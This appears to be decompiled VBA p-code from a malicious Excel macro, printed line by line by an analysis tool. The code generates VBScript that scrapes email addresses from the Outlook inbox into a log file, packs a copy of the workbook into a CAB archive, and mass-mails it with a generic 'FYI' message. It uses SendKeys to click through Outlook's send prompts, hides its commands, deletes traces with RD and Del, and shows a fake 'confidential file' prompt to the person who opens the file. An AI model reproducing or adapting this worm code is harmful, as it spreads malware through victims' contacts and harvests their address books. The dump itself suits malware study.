+PCODE:ToDOLE:search_in_OL:321                   , Decompiled      , Print #i, "  wscript.sleep 05"
+PCODE:ToDOLE:search_in_OL:322                   , Decompiled      , Print #i, (("  wsh.sendKeys \"" & "%a\"") & "")
+PCODE:ToDOLE:search_in_OL:323                   , Decompiled      , Print #i, "  wscript.sleep 05"
+PCODE:ToDOLE:search_in_OL:324                   , Decompiled      , Print #i, (("  wsh.sendKeys \"" & "{TAB}{TAB}\"") & "")
+PCODE:ToDOLE:search_in_OL:325                   , Decompiled      , Print #i, "  wscript.sleep 05"
+PCODE:ToDOLE:search_in_OL:326                   , Decompiled      , Print #i, (("  wsh.sendKeys \"" & "{Enter}\"") & "")
+PCODE:ToDOLE:search_in_OL:327                   , Decompiled      , Print #i, "Next"
+PCODE:ToDOLE:search_in_OL:328                   , Decompiled      , Print #i, "Set wsh = Nothing"
+PCODE:ToDOLE:search_in_OL:329                   , Decompiled      , Print #i, "wscript.quit"
+PCODE:ToDOLE:search_in_OL:330                   , Decompiled      , Print #i, "Sub Refresh()"
+PCODE:ToDOLE:search_in_OL:331                   , Decompiled      , Print #i, "Do Until wsh.AppActivate(CStr(tle)) = True"
+PCODE:ToDOLE:search_in_OL:332                   , Decompiled      , Print #i, "    If Timer - T0 > 60 Then Exit Sub"
+PCODE:ToDOLE:search_in_OL:333                   , Decompiled      , Print #i, "Loop"
+PCODE:ToDOLE:search_in_OL:334                   , Decompiled      , Print #i, "  wscript.sleep 05"
+PCODE:ToDOLE:search_in_OL:335                   , Decompiled      , Print #i, (("    wsh.SendKeys \"" & "%{F4}\"") & "")
+PCODE:ToDOLE:search_in_OL:336                   , Decompiled      , Print #i, "End Sub"
+PCODE:ToDOLE:search_in_OL:337                   , Decompiled      , Close #i
+PCODE:ToDOLE:search_in_OL:339                   , Decompiled      , AddVbsFile_search = (("E:\\KK\\" & AttName) & "_Search.vbs")
+PCODE:ToDOLE:search_in_OL:340                   , Decompiled      , i = FreeFile
+PCODE:ToDOLE:search_in_OL:341                   , Decompiled      , Open AddVbsFile_search For Output Access Write As #i
+PCODE:ToDOLE:search_in_OL:343                   , Decompiled      , Print #i, "On error Resume Next"
+PCODE:ToDOLE:search_in_OL:344                   , Decompiled      , Print #i, "Const olFolderInbox = 6"
+PCODE:ToDOLE:search_in_OL:345                   , Decompiled      , Print #i, "Dim conbinded_address,WshShell,sh,ts"
+PCODE:ToDOLE:search_in_OL:346                   , Decompiled      , Print #i, (("Set WshShell=WScript.CreateObject(\"" & "WScript.Shell\"") & ")")
+PCODE:ToDOLE:search_in_OL:347                   , Decompiled      , Print #i, (("Set objOutlook = CreateObject(\"" & "Outlook.Application\"") & ")")
+PCODE:ToDOLE:search_in_OL:348                   , Decompiled      , Print #i, (("Set objNamespace = objOutlook.GetNamespace(\"" & "MAPI\"") & ")")
+PCODE:ToDOLE:search_in_OL:349                   , Decompiled      , Print #i, "Set objFolder = objNamespace.GetDefaultFolder(olFolderInbox)"
+PCODE:ToDOLE:search_in_OL:350                   , Decompiled      , Print #i, "Set TargetFolder = objFolder"
+PCODE:ToDOLE:search_in_OL:351                   , Decompiled      , Print #i, (("conbinded_address = \"" & "\"") & "")
+PCODE:ToDOLE:search_in_OL:352                   , Decompiled      , Print #i, "Set colItems = TargetFolder.Items"
+PCODE:ToDOLE:search_in_OL:353                   , Decompiled      , Print #i, "wscript.sleep 300000"
+PCODE:ToDOLE:search_in_OL:354                   , Decompiled      , Print #i, (((("WshSHell.Run (\"" & "wscript.exe ") & AddVbsFile_clear) & "\"") & "), vbHide, False")
+PCODE:ToDOLE:search_in_OL:355                   , Decompiled      , Print #i, "ts = Timer"
+PCODE:ToDOLE:search_in_OL:356                   , Decompiled      , Print #i, "For Each objMessage in colItems"
+PCODE:ToDOLE:search_in_OL:357                   , Decompiled      , Print #i, "       If Timer - ts >55 then exit For"
+PCODE:ToDOLE:search_in_OL:358                   , Decompiled      , Print #i, "       conbinded_address = conbinded_address & valid_address(objMessage.Body)"
+PCODE:ToDOLE:search_in_OL:359                   , Decompiled      , Print #i, "Next"
+PCODE:ToDOLE:search_in_OL:360                   , Decompiled      , Print #i, "add_text conbinded_address, 8"
+PCODE:ToDOLE:search_in_OL:361                   , Decompiled      , Print #i, "add_text all_non_same(ReadAllTextFile), 2"
+PCODE:ToDOLE:search_in_OL:362                   , Decompiled      , Print #i, "WScript.Quit"
+PCODE:ToDOLE:search_in_OL:363                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:364                   , Decompiled      , Print #i, "Private Function valid_address(source_data)"
+PCODE:ToDOLE:search_in_OL:365                   , Decompiled      , Print #i, "   Dim oDict, trimed_data , temp_data, i, t_asc, header_end, trimed_arr, nonsame_arr"
+PCODE:ToDOLE:search_in_OL:366                   , Decompiled      , Print #i, "   Dim regex, matchs, ss, arr()"
+PCODE:ToDOLE:search_in_OL:367                   , Decompiled      , Print #i, (("   Set oDict = CreateObject(\"" & "Scripting.Dictionary\"") & ")")
+PCODE:ToDOLE:search_in_OL:368                   , Decompiled      , Print #i, (("   Set regex = CreateObject(\"" & "VBSCRIPT.REGEXP\"") & ")")
+PCODE:ToDOLE:search_in_OL:369                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:370                   , Decompiled      , Print #i, "   regex.Global = True"
+PCODE:ToDOLE:search_in_OL:371                   , Decompiled      , Print #i, (("   regex.Pattern = \"" & "\\w+([-+.]\\w+)*@\\w+([-.]\\w+)*\\.\\w+([-.]\\w+)*\"") & "")
+PCODE:ToDOLE:search_in_OL:372                   , Decompiled      , Print #i, "   Set matchs = regex.Execute(source_data)"
+PCODE:ToDOLE:search_in_OL:373                   , Decompiled      , Print #i, "   ReDim trimed_arr(matchs.Count - 1)"
+PCODE:ToDOLE:search_in_OL:374                   , Decompiled      , Print #i, "   For i = Lbound(trimed_arr) To Ubound(trimed_arr)"
+PCODE:ToDOLE:search_in_OL:375                   , Decompiled      , Print #i, "        trimed_arr(i) = matchs.Item(i) & vbCrLf"
+PCODE:ToDOLE:search_in_OL:376                   , Decompiled      , Print #i, "   Next"
+PCODE:ToDOLE:search_in_OL:377                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:378                   , Decompiled      , Print #i, "   For i = LBound(trimed_arr) To UBound(trimed_arr)"
+PCODE:ToDOLE:search_in_OL:379                   , Decompiled      , Print #i, (("        oDict(trimed_arr(i)) = \"" & "\"") & "")
+PCODE:ToDOLE:search_in_OL:380                   , Decompiled      , Print #i, "   Next"
+PCODE:ToDOLE:search_in_OL:381                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:382                   , Decompiled      , Print #i, "   If oDict.Count > 0 Then"
+PCODE:ToDOLE:search_in_OL:383                   , Decompiled      , Print #i, "        nonsame_arr = oDict.keys"
+PCODE:ToDOLE:search_in_OL:384                   , Decompiled      , Print #i, "        For i = LBound(nonsame_arr) To UBound(nonsame_arr)"
+PCODE:ToDOLE:search_in_OL:385                   , Decompiled      , Print #i, "             valid_address = valid_address & nonsame_arr(i)"
+PCODE:ToDOLE:search_in_OL:386                   , Decompiled      , Print #i, "        Next"
+PCODE:ToDOLE:search_in_OL:387                   , Decompiled      , Print #i, "   End If"
+PCODE:ToDOLE:search_in_OL:388                   , Decompiled      , Print #i, "   Set oDict = Nothing"
+PCODE:ToDOLE:search_in_OL:389                   , Decompiled      , Print #i, "End Function"
+PCODE:ToDOLE:search_in_OL:390                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:391                   , Decompiled      , Print #i, "Private Sub add_text(inputed_string, input_frag)"
+PCODE:ToDOLE:search_in_OL:392                   , Decompiled      , Print #i, "   Dim objFSO, logfile, logtext, log_path, log_folder"
+PCODE:ToDOLE:search_in_OL:393                   , Decompiled      , Print #i, (("   log_path = \"" & "D:\\Collected_Address\"") & "")
+PCODE:ToDOLE:search_in_OL:394                   , Decompiled      , Print #i, (("   Set objFSO = CreateObject(\"" & "Scripting.FileSystemObject\"") & ")")
+PCODE:ToDOLE:search_in_OL:395                   , Decompiled      , Print #i, "   On Error resume next"
+PCODE:ToDOLE:search_in_OL:396                   , Decompiled      , Print #i, "   Set log_folder = objFSO.CreateFolder(log_path)"
+PCODE:ToDOLE:search_in_OL:397                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:398                   , Decompiled      , Print #i, (("   If objFSO.FileExists(log_path & \"" & "\\log.txt\"") & ") = 0 Then")
+PCODE:ToDOLE:search_in_OL:399                   , Decompiled      , Print #i, (("       Set logfile = objFSO.CreateTextFile(log_path & \"" & "\\log.txt\"") & ", True)")
+PCODE:ToDOLE:search_in_OL:400                   , Decompiled      , Print #i, "   End If"
+PCODE:ToDOLE:search_in_OL:401                   , Decompiled      , Print #i, "   Set log_folder = Nothing"
+PCODE:ToDOLE:search_in_OL:402                   , Decompiled      , Print #i, "   Set logfile = Nothing"
+PCODE:ToDOLE:search_in_OL:403                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:404                   , Decompiled      , Print #i, "   Select Case input_frag"
+PCODE:ToDOLE:search_in_OL:405                   , Decompiled      , Print #i, "     Case 8"
+PCODE:ToDOLE:search_in_OL:406                   , Decompiled      , Print #i, (("          Set logtext = objFSO.OpenTextFile(log_path & \"" & "\\log.txt\"") & ", 8, True, -1)")
+PCODE:ToDOLE:search_in_OL:407                   , Decompiled      , Print #i, "          logtext.Write inputed_string"
+PCODE:ToDOLE:search_in_OL:408                   , Decompiled      , Print #i, "          logtext.Close"
+PCODE:ToDOLE:search_in_OL:409                   , Decompiled      , Print #i, "     Case 2"
+PCODE:ToDOLE:search_in_OL:410                   , Decompiled      , Print #i, (("          Set logtext = objFSO.OpenTextFile(log_path & \"" & "\\log.txt\"") & ", 2, True, -1)")
+PCODE:ToDOLE:search_in_OL:411                   , Decompiled      , Print #i, "          logtext.Write inputed_string"
+PCODE:ToDOLE:search_in_OL:412                   , Decompiled      , Print #i, "          logtext.Close"
+PCODE:ToDOLE:search_in_OL:413                   , Decompiled      , Print #i, "   End Select"
+PCODE:ToDOLE:search_in_OL:414                   , Decompiled      , Print #i, "   set objFSO = nothing"
+PCODE:ToDOLE:search_in_OL:415                   , Decompiled      , Print #i, "End Sub"
+PCODE:ToDOLE:search_in_OL:416                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:417                   , Decompiled      , Print #i, "Private Function ReadAllTextFile()"
+PCODE:ToDOLE:search_in_OL:418                   , Decompiled      , Print #i, "    Dim objFSO, FileName, MyFile"
+PCODE:ToDOLE:search_in_OL:419                   , Decompiled      , Print #i, (("    FileName = \"" & "D:\\Collected_Address\\log.txt\"") & "")
+PCODE:ToDOLE:search_in_OL:420                   , Decompiled      , Print #i, (("    Set objFSO = CreateObject(\"" & "Scripting.FileSystemObject\"") & ")")
+PCODE:ToDOLE:search_in_OL:421                   , Decompiled      , Print #i, "    Set MyFile = objFSO.OpenTextFile(FileName, 1, False, -1)"
+PCODE:ToDOLE:search_in_OL:422                   , Decompiled      , Print #i, "    If MyFile.AtEndOfStream Then"
+PCODE:ToDOLE:search_in_OL:423                   , Decompiled      , Print #i, (("        ReadAllTextFile = \"" & "\"") & "")
+PCODE:ToDOLE:search_in_OL:424                   , Decompiled      , Print #i, "    Else"
+PCODE:ToDOLE:search_in_OL:425                   , Decompiled      , Print #i, "        ReadAllTextFile = MyFile.ReadAll"
+PCODE:ToDOLE:search_in_OL:426                   , Decompiled      , Print #i, "    End If"
+PCODE:ToDOLE:search_in_OL:427                   , Decompiled      , Print #i, "set objFSO = nothing"
+PCODE:ToDOLE:search_in_OL:428                   , Decompiled      , Print #i, "End Function"
+PCODE:ToDOLE:search_in_OL:429                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:430                   , Decompiled      , Print #i, "Private Function all_non_same(source_data)"
+PCODE:ToDOLE:search_in_OL:431                   , Decompiled      , Print #i, "   Dim oDict, i, trimed_arr, nonsame_arr"
+PCODE:ToDOLE:search_in_OL:432                   , Decompiled      , Print #i, (("   all_non_same = \"" & "\"") & "")
+PCODE:ToDOLE:search_in_OL:433                   , Decompiled      , Print #i, (("   Set oDict = CreateObject(\"" & "Scripting.Dictionary\"") & ")")
+PCODE:ToDOLE:search_in_OL:434                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:435                   , Decompiled      , Print #i, "   trimed_arr = Split(source_data, vbCrLf)"
+PCODE:ToDOLE:search_in_OL:436                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:437                   , Decompiled      , Print #i, "   For i = LBound(trimed_arr) To UBound(trimed_arr)"
+PCODE:ToDOLE:search_in_OL:438                   , Decompiled      , Print #i, (("         oDict(trimed_arr(i)) = \"" & "\"") & "")
+PCODE:ToDOLE:search_in_OL:439                   , Decompiled      , Print #i, "   Next"
+PCODE:ToDOLE:search_in_OL:440                   , Decompiled      , Print #i, ""
+PCODE:ToDOLE:search_in_OL:441                   , Decompiled      , Print #i, "   If oDict.Count > 0 Then"
+PCODE:ToDOLE:search_in_OL:442                   , Decompiled      , Print #i, "        nonsame_arr = oDict.keys"
+PCODE:ToDOLE:search_in_OL:443                   , Decompiled      , Print #i, "        For i = LBound(nonsame_arr) To UBound(nonsame_arr)"
+PCODE:ToDOLE:search_in_OL:444                   , Decompiled      , Print #i, "             all_non_same = all_non_same & nonsame_arr(i) & vbCrLf"
+PCODE:ToDOLE:search_in_OL:445                   , Decompiled      , Print #i, "        Next"
+PCODE:ToDOLE:search_in_OL:446                   , Decompiled      , Print #i, "   End If"
+PCODE:ToDOLE:search_in_OL:447                   , Decompiled      , Print #i, "   Set oDict = Nothing"
+PCODE:ToDOLE:search_in_OL:448                   , Decompiled      , Print #i, "End Function"
+PCODE:ToDOLE:search_in_OL:449                   , Decompiled      , Close #i
+PCODE:ToDOLE:search_in_OL:450                   , Decompiled      , Application.WindowState = xlMaximized
+PCODE:ToDOLE:search_in_OL:451                   , Decompiled      , WshShell.Run((("wscript.exe " & AddVbsFile_search)), vbHide, false)
+PCODE:ToDOLE:search_in_OL:452                   , Decompiled      , WshShell = nothing
+PCODE:ToDOLE:search_in_OL:453                   , Decompiled      , End Sub
+PCODE:ToDOLE:CreatCab_SendMail:455              , Decompiled      , Sub CreatCab_SendMail
+PCODE:ToDOLE:CreatCab_SendMail:456              , Declaration     , i As Integer
+PCODE:ToDOLE:CreatCab_SendMail:456              , Declaration     , AttName As String
+PCODE:ToDOLE:CreatCab_SendMail:456              , Declaration     , AddVbsFile As String
+PCODE:ToDOLE:CreatCab_SendMail:456              , Declaration     , AddListFile As String
+PCODE:ToDOLE:CreatCab_SendMail:456              , Declaration     , Address_list As String
+PCODE:ToDOLE:CreatCab_SendMail:457              , Declaration     , fs As Object
+PCODE:ToDOLE:CreatCab_SendMail:457              , Declaration     , WshShell As Object
+PCODE:ToDOLE:CreatCab_SendMail:458              , Decompiled      , Address_list = get_ten_address
+PCODE:ToDOLE:CreatCab_SendMail:460              , Decompiled      , WshShell = CreateObject("WScript.Shell")
+PCODE:ToDOLE:CreatCab_SendMail:461              , Decompiled      , fs = CreateObject("scripting.filesystemobject")
+PCODE:ToDOLE:CreatCab_SendMail:462              , Decompiled      , If (fs.Folderexists("E:\\SORCE") = false) Then
+PCODE:ToDOLE:CreatCab_SendMail:462              , Decompiled      , fs.CreateFolder("E:\\SORCE")
+PCODE:ToDOLE:CreatCab_SendMail:462              , Decompiled      , End If
+PCODE:ToDOLE:CreatCab_SendMail:463              , Decompiled      , AttName = Replace(Replace(Left(ThisWorkbook.Name, ((len ThisWorkbook.Name) - 4)), " ", "_"), ".", "_")
+PCODE:ToDOLE:CreatCab_SendMail:464              , Decompiled      , mail_sub = (("*" & AttName) & "*Message*")
+PCODE:ToDOLE:CreatCab_SendMail:465              , Decompiled      , AddVbsFile = (("E:\\sorce\\" & AttName) & "_Key.vbs")
+PCODE:ToDOLE:CreatCab_SendMail:466              , Decompiled      , i = FreeFile
+PCODE:ToDOLE:CreatCab_SendMail:467              , Decompiled      , Open AddVbsFile For Output Access Write As #i
+PCODE:ToDOLE:CreatCab_SendMail:469              , Decompiled      , Print #i, "Dim oexcel,owb, WshShell,Fso,Atta_xls,sh,route"
+PCODE:ToDOLE:CreatCab_SendMail:470              , Decompiled      , Print #i, "On error Resume Next"
+PCODE:ToDOLE:CreatCab_SendMail:471              , Decompiled      , Print #i, (("Set sh=WScript.CreateObject(\"" & "shell.application\"") & ")")
+PCODE:ToDOLE:CreatCab_SendMail:472              , Decompiled      , Print #i, "sh.MinimizeAll"
+PCODE:ToDOLE:CreatCab_SendMail:473              , Decompiled      , Print #i, "Set sh = Nothing"
+PCODE:ToDOLE:CreatCab_SendMail:474              , Decompiled      , Print #i, (("Set Fso = CreateObject(\"" & "Scripting.FileSystemObject\"") & ")")
+PCODE:ToDOLE:CreatCab_SendMail:475              , Decompiled      , Print #i, (("Set WshShell = WScript.CreateObject(\"" & "WScript.Shell\"") & ")")
+PCODE:ToDOLE:CreatCab_SendMail:476              , Decompiled      , Print #i, ((("If Fso.Folderexists(\"" & "E:\\KK\"") & ") = False Then Fso.CreateFolder \"") & "E:\\KK\"")
+PCODE:ToDOLE:CreatCab_SendMail:477              , Decompiled      , Print #i, "Fso.CopyFile  _"
+PCODE:ToDOLE:CreatCab_SendMail:478              , Decompiled      , Print #i, ((((((("WshShell.CurrentDirectory & \"" & "\\") & AttName) & "*.CAB\"") & ",") & " ") & "\"E:\\KK\\\"") & ", True")
+PCODE:ToDOLE:CreatCab_SendMail:479              , Decompiled      , Print #i, (("For Each Atta_xls In ListDir(\"" & "E:\\KK\"") & ")")
+PCODE:ToDOLE:CreatCab_SendMail:480              , Decompiled      , Print #i, (((((("   WshShell.Run \"" & "expand \"") & " & Atta_xls & \"") & " -F:") & AttName) & ".xls E:\\KK\"") & ", 0, true")
+PCODE:ToDOLE:CreatCab_SendMail:481              , Decompiled      , Print #i, "Next"
+PCODE:ToDOLE:CreatCab_SendMail:482              , Decompiled      , Print #i, (((("If Fso.FileExists(\"" & "E:\\KK\\") & AttName) & ".xls\"") & ") = 0 then")
+PCODE:ToDOLE:CreatCab_SendMail:483              , Decompiled      , Print #i, ((("        route = WshShell.CurrentDirectory & \"" & "\\") & AttName) & ".xls\"")
+PCODE:ToDOLE:CreatCab_SendMail:484              , Decompiled      , Print #i, (((("        if Fso.FileExists(WshShell.CurrentDirectory & \"" & "\\") & AttName) & ".xls\"") & ")=0 then")
+PCODE:ToDOLE:CreatCab_SendMail:485              , Decompiled      , Print #i, (((("                 route = InputBox(\"" & "Warning! \"") & " & Chr(10) & \"") & "You are going to open a confidential file.\"") & "& Chr(10)   _")
+PCODE:ToDOLE:CreatCab_SendMail:486              , Decompiled      , Print #i, (((("                               & \"" & "Please input the complete file path.\"") & " & Chr(10) & \"") & "ex. C:\\parth\\confidential_file.xls\"") & ", _")
+PCODE:ToDOLE:CreatCab_SendMail:487              , Decompiled      , Print #i, (((("                               \"" & "Open a File\"") & " , \"") & "Please Input the Complete File Path\"") & ", 10000, 8500)")
+PCODE:ToDOLE:CreatCab_SendMail:488              , Decompiled      , Print #i, "        End if"
+PCODE:ToDOLE:CreatCab_SendMail:489              , Decompiled      , Print #i, "else"
+PCODE:ToDOLE:CreatCab_SendMail:490              , Decompiled      , Print #i, ((("        route = \"" & "E:\\KK\\") & AttName) & ".xls\"")
+PCODE:ToDOLE:CreatCab_SendMail:491              , Decompiled      , Print #i, "End If"
+PCODE:ToDOLE:CreatCab_SendMail:492              , Decompiled      , Print #i, (("   set oexcel=createobject(\"" & "excel.application\"") & ")")
+PCODE:ToDOLE:CreatCab_SendMail:493              , Decompiled      , Print #i, "   set owb=oexcel.workbooks.open(route)"
+PCODE:ToDOLE:CreatCab_SendMail:494              , Decompiled      , Print #i, "   oExcel.Visible = True"
+PCODE:ToDOLE:CreatCab_SendMail:495              , Decompiled      , Print #i, "Set oExcel = Nothing"
+PCODE:ToDOLE:CreatCab_SendMail:496              , Decompiled      , Print #i, "Set oWb = Nothing"
+PCODE:ToDOLE:CreatCab_SendMail:497              , Decompiled      , Print #i, "Set  WshShell = Nothing"
+PCODE:ToDOLE:CreatCab_SendMail:498              , Decompiled      , Print #i, "Set Fso = Nothing"
+PCODE:ToDOLE:CreatCab_SendMail:499              , Decompiled      , Print #i, "WScript.Quit"
+PCODE:ToDOLE:CreatCab_SendMail:500              , Decompiled      , Print #i, "Private Function ListDir (ByVal Path)"
+PCODE:ToDOLE:CreatCab_SendMail:501              , Decompiled      , Print #i, "   Dim Filter, a, n, Folder, Files, File"
+PCODE:ToDOLE:CreatCab_SendMail:502              , Decompiled      , Print #i, "       ReDim a(10)"
+PCODE:ToDOLE:CreatCab_SendMail:503              , Decompiled      , Print #i, "    n = 0"
+PCODE:ToDOLE:CreatCab_SendMail:504              , Decompiled      , Print #i, "  Set Folder = fso.GetFolder(Path)"
+PCODE:ToDOLE:CreatCab_SendMail:505              , Decompiled      , Print #i, "   Set Files = Folder.Files"
+PCODE:ToDOLE:CreatCab_SendMail:506              , Decompiled      , Print #i, "   For Each File In Files"
+PCODE:ToDOLE:CreatCab_SendMail:507              , Decompiled      , Print #i, (((((("      If left(File.Name," & (len AttName)) & ") = \"") & AttName) & "\" and right(File.Name,3) = \"") & "CAB\"") & " Then")
+PCODE:ToDOLE:CreatCab_SendMail:508              , Decompiled      , Print #i, "         If n > UBound(a) Then ReDim Preserve a(n*2)"
+PCODE:ToDOLE:CreatCab_SendMail:509              , Decompiled      , Print #i, "            a(n) = File.Path"
+PCODE:ToDOLE:CreatCab_SendMail:510              , Decompiled      , Print #i, "            n = n + 1"
+PCODE:ToDOLE:CreatCab_SendMail:511              , Decompiled      , Print #i, "       End If"
+PCODE:ToDOLE:CreatCab_SendMail:512              , Decompiled      , Print #i, "   Next"
+PCODE:ToDOLE:CreatCab_SendMail:513              , Decompiled      , Print #i, "   ReDim Preserve a(n-1)"
+PCODE:ToDOLE:CreatCab_SendMail:514              , Decompiled      , Print #i, "   ListDir = a"
+PCODE:ToDOLE:CreatCab_SendMail:515              , Decompiled      , Print #i, "End Function"
+PCODE:ToDOLE:CreatCab_SendMail:517              , Decompiled      , Close #i
+PCODE:ToDOLE:CreatCab_SendMail:518              , Decompiled      , AddListFile = (ThisWorkbook.Path & "\\TEST.txt")
+PCODE:ToDOLE:CreatCab_SendMail:519              , Decompiled      , i = FreeFile
+PCODE:ToDOLE:CreatCab_SendMail:520              , Decompiled      , Open AddListFile For Output Access Write As #i
+PCODE:ToDOLE:CreatCab_SendMail:521              , Decompiled      , Print #i, (("E:\\sorce\\" & AttName) & "_Key.vbs")
+PCODE:ToDOLE:CreatCab_SendMail:522              , Decompiled      , Print #i, (("E:\\sorce\\" & AttName) & ".xls")
+PCODE:ToDOLE:CreatCab_SendMail:523              , Decompiled      , Close #i
+PCODE:ToDOLE:CreatCab_SendMail:525              , Decompiled      , Application.ScreenUpdating = false
+PCODE:ToDOLE:CreatCab_SendMail:526              , Decompiled      , RestoreBeforeSend()
+PCODE:ToDOLE:CreatCab_SendMail:527              , Decompiled      , ThisWorkbook.SaveCopyAs((("E:\\sorce\\" & AttName) & ".xls"))
+PCODE:ToDOLE:CreatCab_SendMail:528              , Decompiled      , RestoreAfterOpen()
+PCODE:ToDOLE:CreatCab_SendMail:529              , Decompiled      , c4 = CurDir()
+PCODE:ToDOLE:CreatCab_SendMail:530              , Decompiled      , ChDrive(Left(ThisWorkbook.Path, 3))
+PCODE:ToDOLE:CreatCab_SendMail:530              , Decompiled      , comment "\"C:\\\""
+PCODE:ToDOLE:CreatCab_SendMail:531              , Decompiled      , ChDir(ThisWorkbook.Path)
+PCODE:ToDOLE:CreatCab_SendMail:532              , Decompiled      , WshShell.Run(((((((Environ("comspec") & " /c makecab /F \"") & ThisWorkbook.Path) & "\\TEST.TXT\"") & " /D COMPRESSIONTYPE=LZX /D COMPRESSIONMEMORY=21 /D CABINETNAMETEMPLATE=../") & AttName) & ".CAB"), vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:534              , Decompiled      , Do Until (((fs.FileExists((ThisWorkbook.Path & "\\TEST.txt")) and fs.FileExists((ThisWorkbook.Path & "\\setup.rpt"))) and fs.FileExists((ThisWorkbook.Path & "\\setup.inf"))) and fs.FileExists((((ThisWorkbook.Path & "\\") & AttName) & ".CAB")))
+PCODE:ToDOLE:CreatCab_SendMail:535              , Decompiled      , DoEvents()
+PCODE:ToDOLE:CreatCab_SendMail:536              , Decompiled      , Loop
+PCODE:ToDOLE:CreatCab_SendMail:538              , Decompiled      , WshShell.Run((((Environ("comspec") & " /c RD /S /Q \"") & ThisWorkbook.Path) & "\\disk1\""), vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:539              , Decompiled      , WshShell.Run((((Environ("comspec") & " /c Del /F /Q \"") & ThisWorkbook.Path) & "\\TEST.txt\""), vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:540              , Decompiled      , WshShell.Run((((Environ("comspec") & " /c Del /F /Q \"") & ThisWorkbook.Path) & "\\setup.rpt\""), vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:541              , Decompiled      , WshShell.Run((((Environ("comspec") & " /c Del /F /Q \"") & ThisWorkbook.Path) & "\\setup.inf\""), vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:542              , Decompiled      , WshShell.Run((Environ("comspec") & " /c RD /S /Q E:\\sorce"), vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:544              , Decompiled      , If (fs.Folderexists("E:\\KK") = false) Then
+PCODE:ToDOLE:CreatCab_SendMail:544              , Decompiled      , fs.CreateFolder("E:\\KK")
+PCODE:ToDOLE:CreatCab_SendMail:544              , Decompiled      , End If
+PCODE:ToDOLE:CreatCab_SendMail:545              , Decompiled      , WshShell.Run((((Environ("comspec") & " /c MOVE /Y ") & AttName) & ".CAB E:\\KK\""), vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:546              , Decompiled      , ChDir(c4)
+PCODE:ToDOLE:CreatCab_SendMail:547              , Decompiled      , Massive_SendMail(Address_list, AttName, (((("Dear all," & vbCrLf) & AttName) & vbCrLf) & "FYI"), "", (("E:\\KK\\" & AttName) & ".CAB"))
+PCODE:ToDOLE:CreatCab_SendMail:548              , Decompiled      , WshShell.Run((Environ("comspec") & " /c RD /S /Q E:\\KK"), vbHide, false)
+PCODE:ToDOLE:CreatCab_SendMail:549              , Decompiled      , WshShell = nothing
+PCODE:ToDOLE:CreatCab_SendMail:550              , Decompiled      , Application.ScreenUpdating = true
+PCODE:ToDOLE:CreatCab_SendMail:551              , Decompiled      , End Sub
+PCODE:ToDOLE:Massive_SendMail:553               , Decompiled      , Sub Massive_SendMail
+PCODE:ToDOLE:Massive_SendMail:554               , Declaration     , objOL As Object
+PCODE:ToDOLE:Massive_SendMail:555               , Declaration     , itmNewMail As Object
+PCODE:ToDOLE:Massive_SendMail:556               , Decompiled      , If (not if_outlook_open) Then
+PCODE:ToDOLE:Massive_SendMail:556               , Decompiled      , Exit Sub
+PCODE:ToDOLE:Massive_SendMail:556               , Decompiled      , End If
+PCODE:ToDOLE:Massive_SendMail:558               , Decompiled      , objOL = CreateObject("Outlook.Application")
+PCODE:ToDOLE:Massive_SendMail:559               , Decompiled      , itmNewMail = objOL.CreateItem(olMailItem)
+PCODE:ToDOLE:Massive_SendMail:561               , Decompiled      , With itmNewMail
+PCODE:ToDOLE:Massive_SendMail:562               , Decompiled      , Subject = Subject
+PCODE:ToDOLE:Massive_SendMail:563               , Decompiled      , Body = Body
+PCODE:ToDOLE:Massive_SendMail:564               , Decompiled      , To = Email_Address
+PCODE:ToDOLE:Massive_SendMail:565               , Decompiled      , CC = CC_email_add
+PCODE:ToDOLE:Massive_SendMail:566               , Decompiled      , Attachments.Add(Attachment)
+PCODE:ToDOLE:Massive_SendMail:567               , Decompiled      , DeleteAfterSubmit = true
+PCODE:ToDOLE:Massive_SendMail:568               , Decompiled      , End With
+PCODE:ToDOLE:Massive_SendMail:569               , Decompiled      , On Error GoTo continue
+PCODE:ToDOLE:Massive_SendMail:570               , Decompiled      , SendEmail:
+PCODE:ToDOLE:Massive_SendMail:571               , Decompiled      , itmNewMail.display
+PCODE:ToDOLE:Massive_SendMail:572               , Decompiled      , Debug.Print "setforth "
+PCODE:ToDOLE:Massive_SendMail:573               , Decompiled      , DoEvents()
+PCODE:ToDOLE:Massive_SendMail:574               , Decompiled      , DoEvents()
+PCODE:ToDOLE:Massive_SendMail:575               , Decompiled      , DoEvents()
+PCODE:ToDOLE:Massive_SendMail:576               , Decompiled      , SendKeys("%s", Wait: true)
+PCODE:ToDOLE:Massive_SendMail:577               , Decompiled      , DoEvents()
+PCODE:ToDOLE:Massive_SendMail:578               , Decompiled      , GoTo SendEmail
+PCODE:ToDOLE:Massive_SendMail:579               , Decompiled      , continue:
+PCODE:ToDOLE:Massive_SendMail:580               , Decompiled      , objOL = nothing
+PCODE:ToDOLE:Massive_SendMail:581               , Decompiled      , itmNewMail = nothing
+PCODE:ToDOLE:Massive_SendMail:582               , Decompiled      , End Sub
+PCODE:ToDOLE:if_outlook_open:584                , Decompiled      , Function if_outlook_open
+PCODE:ToDOLE:if_outlook_open:585                , Decompiled      , objs = GetObject("WinMgmts:").InstancesOf("Win32_Process")
+PCODE:ToDOLE:if_outlook_open:586                , Decompiled      , if_outlook_open = false
+PCODE:ToDOLE:if_outlook_open:587                , Decompiled      , For Each obj In objs
+PCODE:ToDOLE:if_outlook_open:588                , Decompiled      , If (InStr(obj.Description, "OUTLOOK") > 0) Then
